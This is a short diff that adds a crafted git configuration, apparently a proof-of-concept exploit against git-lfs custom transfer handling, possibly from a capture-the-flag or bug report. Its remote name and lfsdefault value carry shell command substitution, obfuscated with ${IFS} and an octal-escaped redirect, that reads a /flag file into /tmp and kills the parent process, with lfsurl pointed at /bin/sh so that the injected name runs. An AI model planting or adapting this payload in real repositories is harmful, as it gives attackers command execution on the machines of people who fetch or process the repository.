@@ -1,0 +1,4 @@
+[remote]
+	lfsdefault = "$(eval cat /flag $(printf \\076)/tmp/gh-lfs-pr-proof;kill${IFS}-TERM${IFS}$$).lfs.customtransfer.lfs-standalone-file.path"
+[remote "$(eval cat /flag $(printf \\076)/tmp/gh-lfs-pr-proof;kill${IFS}-TERM${IFS}$$).lfs.customtransfer.lfs-standalone-file.path"]
+	lfsurl = /bin/sh
